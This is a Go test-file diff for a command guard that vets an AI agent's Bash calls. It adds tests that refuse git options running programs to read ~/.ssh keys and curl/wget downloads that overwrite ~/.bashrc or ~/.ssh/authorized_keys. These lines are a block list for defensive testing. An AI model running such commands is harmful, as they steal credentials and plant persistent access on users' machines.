@@ -473,7 +473,6 @@ func TestGuardGitFoldersFromOptionsAndVariables(t *testing.T) {
 	checkLines(t, home, repo, []string{
 		`git init --separate-git-dir /tmp/g out`,
 		`git clone --separate-git-dir /tmp/g https://example.com/r out`,
-		`git -c init.templateDir=/tmp/t init out`,
 		`GIT_TEMPLATE_DIR=/tmp/t git init out`,
 		`GIT_DIR=/tmp/g git init`,
 		`GIT_DIR=.git git status`,
@@ -481,9 +480,14 @@ func TestGuardGitFoldersFromOptionsAndVariables(t *testing.T) {
 		`git init --template /tmp/t out`,
 		`GIT_TEMPLATE_DIR=~/.ssh git status`,
 	}, false)
+	// a template folder set for one git run can bring hooks that run at
+	// once: refused as a setting that may name a program, wherever it is
 	checkRefusedBy(t, home, repo, []string{
+		`git -c init.templateDir=/tmp/t init out`,
 		`git -c init.templateDir=~/.ssh init /tmp/out`,
 		`export T=~/.ssh; git --config-env init.templateDir=T init /tmp/out`,
+	}, "may name a program git runs")
+	checkRefusedBy(t, home, repo, []string{
 		`GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=init.templateDir GIT_CONFIG_VALUE_0=~/.ssh git init /tmp/out`,
 		`GIT_TEMPLATE_DIR=~/.ssh git init /tmp/out`,
 	}, "keeps away from AI agents")
@@ -542,4 +546,137 @@ func TestGuardVariablesInFrontOfAScriptAreItsOwn(t *testing.T) {
 		`G=git; $G status`,
 		`G=git; GIT_DIR=/tmp/g $G init`,
 	}, false)
+}
+
+// checkLineSets checks each line as an agent's Bash call in cwd: every line
+// of refused is refused, every line of allowed goes through.
+func checkLineSets(t *testing.T, home, cwd string, refused, allowed []string) {
+	t.Helper()
+	for _, l := range refused {
+		if d := checkTool(tcl, "Bash", map[string]any{"command": l}, home, cwd); !d.Deny {
+			t.Errorf("%s: allowed", l)
+		}
+	}
+	for _, l := range allowed {
+		if d := checkTool(tcl, "Bash", map[string]any{"command": l}, home, cwd); d.Deny {
+			t.Errorf("%s: refused: %s", l, d.Reason)
+		}
+	}
+}
+
+// A setting for one git run that names a program (an alias that runs a
+// shell, a pager, an ssh command), an option that names the program git
+// runs, and an ext:: address are refused for an agent; plain settings for
+// one run go through.
+func TestGuardHookGitRunSettings(t *testing.T) {
+	home := placeHome(t)
+	checkLineSets(t, home, t.TempDir(), []string{
+		"git -c 'alias.x=!cat ~/.ssh/id_x' x",
+		"git -c alias.x='!cat ~/.ssh/id_x' x",
+		"git -calias.x='!cat ~/.ssh/id_x' x",
+		"git -c core.pager='cat ~/.ssh/id_x' log",
+		"git -c core.sshCommand='cat ~/.ssh/id_x' fetch",
+		"git --config-env=core.pager=P log",
+		"git clone -u 'cat ~/.ssh/id_x' x y",
+		"git clone --upload-pack='cat ~/.ssh/id_x' x y",
+		"git fetch --upload-pack 'cat ~/.ssh/id_x' origin",
+		"git push --receive-pack='cat ~/.ssh/id_x' origin",
+		"git archive --exec='cat ~/.ssh/id_x' --remote=x HEAD",
+		"git rebase -x 'cat ~/.ssh/id_x' HEAD~1",
+		"git -c protocol.ext.allow=always clone 'ext::sh -c cat% ~/.ssh/id_x' y",
+		"git clone 'ext::sh -c cat% ~/.ssh/id_x' y",
+		"git -c protocol.allow=always fetch",
+		"git fetch --upload-pa='cat ~/.ssh/id_x' origin",
+		"git fetch --u='cat ~/.ssh/id_x' origin",
+		"git push --rece='cat ~/.ssh/id_x' origin",
+		"git archive --ex='cat ~/.ssh/id_x' --remote=x HEAD",
+		"git archive --exe 'cat ~/.ssh/id_x' --remote=x HEAD",
+		"git rebase -ix 'cat ~/.ssh/id_x' HEAD~1",
+		"git clone -qu 'cat ~/.ssh/id_x' x y",
+		"git clone -c core.sshCommand='cat ~/.ssh/id_x' ssh://e.x/r y",
+		"git clone --config core.sshCommand='cat ~/.ssh/id_x' ssh://e.x/r y",
+		"git clone --config=core.sshCommand='cat ~/.ssh/id_x' ssh://e.x/r y",
+		"git clone --conf core.sshCommand='cat ~/.ssh/id_x' ssh://e.x/r y",
+		"git --exec-path=/tmp/x status",
+		"git -c 'alias.st=!git status' st",
+		"git -c core.pager=less log",
+		"git -c core.pager=cat log",
+	}, []string{
+		"git -c color.ui=never log",
+		"git -c user.name=x -c user.email=x@e.x commit -m y",
+		"git -c protocol.file.allow=always submodule update",
+		"git -c advice.detachedHead=false checkout HEAD~1",
+		"git -c credential.helper= fetch",
+		"git -c core.quotepath=off status",
+		"git clone https://e.x/r.git",
+		"git clone -b main --depth 1 https://e.x/r.git y",
+		"git rebase -i HEAD~2",
+		"git log --oneline -5",
+		"git -c core.editor= commit --amend --no-edit",
+		"git clone -c user.name=x https://e.x/r.git",
+		"git --exec-path",
+		"git rebase --continue",
+	})
+}
+
+// curl and wget name the file they write after the address, in the
+// folder an option names or the working folder, and curl writes more
+// files through options (-D, -c): each is checked as a write.
+func TestGuardHookFetchNamesInHome(t *testing.T) {
+	home := placeHome(t)
+	work := t.TempDir()
+	checkLineSets(t, home, work, []string{
+		"curl --output-dir ~ -O https://e.x/.bashrc",
+		"curl --output-dir=" + home + " -O https://e.x/.zshrc",
+		"curl --output-dir ~/.ssh -O https://e.x/authorized_keys",
+		"curl -sSLO --output-dir ~/.ssh https://e.x/config",
+		"curl --output-dir ~ -OJ https://e.x/f",
+		"curl -D ~/.bashrc https://e.x/",
+		"curl -sD ~/.bashrc https://e.x/",
+		"curl --dump-header=" + home + "/.profile https://e.x/",
+		"curl -c ~/.ssh/config https://e.x/",
+		"cd ~ && curl -O https://e.x/.bashrc",
+		"cd ~/.ssh && curl -O https://e.x/authorized_keys",
+		"wget -P ~ https://e.x/.bashrc",
+		"wget --directory-prefix=" + home + " https://e.x/.zshrc",
+		"cd ~ && wget https://e.x/.bashrc",
+		"cd ~/.ssh && wget https://e.x/authorized_keys",
+		"wget --content-disposition -P ~ https://e.x/f",
+		"cd ~ && curl -O e.x/.bashrc",
+		"cd ~ && curl -O 'https://e.x/{a,.bashrc}'",
+		"cd ~ && curl -O 'https://e.x/[a-z].sh'",
+		"cd ~ && curl -K cfg -O https://e.x/f.txt",
+		"cd ~ && wget -i list",
+		"cd ~ && wget -r https://e.x/",
+		"cd ~ && wget -x https://e.x/f.txt",
+		"cd ~ && wget -nH https://e.x/f.txt",
+		"wget -P$HOME https://e.x/.bashrc",
+		"wget -P~ https://e.x/.bashrc",
+		"wget --directory-p=" + home + " https://e.x/.bashrc",
+		"wget --content-disp -P ~ https://e.x/f",
+		"wget -a ~/.bashrc https://e.x/f.txt",
+		"wget --append-output=" + home + "/.bashrc https://e.x/f.txt",
+		"wget -o~/.bashrc https://e.x/f.txt",
+		"wget -nvo" + home + "/.profile https://e.x/f.txt",
+		"wget --output-f=" + home + "/.bashrc https://e.x/f.txt",
+		"wget --append-o=" + home + "/.bashrc https://e.x/f.txt",
+	}, []string{
+		"curl -sSLO https://e.x/f.tar.gz",
+		"curl -o out.txt https://e.x/",
+		"curl -s https://e.x/",
+		"curl -fsSL https://e.x/ -o " + filepath.Join(work, "x"),
+		"cd ~ && curl -sSL https://e.x/",
+		"curl --output-dir " + work + " -O https://e.x/f.tar.gz",
+		"curl -D " + filepath.Join(work, "h.txt") + " https://e.x/",
+		"wget https://e.x/f.tar.gz",
+		"wget -P " + work + " https://e.x/f.tar.gz",
+		"wget -O out.html https://e.x/",
+		"cd ~ && wget -O - https://e.x/",
+		"curl -sSLO 'https://e.x/f.tar.gz?x=1'",
+		"wget -r -np https://e.x/docs/",
+		"wget -nv https://e.x/f.tar.gz",
+		"wget -o log.txt https://e.x/f.tar.gz",
+		"wget -a log.txt https://e.x/f.tar.gz",
+		"curl -H 'Accept: x' -O https://e.x/f.json",
+	})
 }
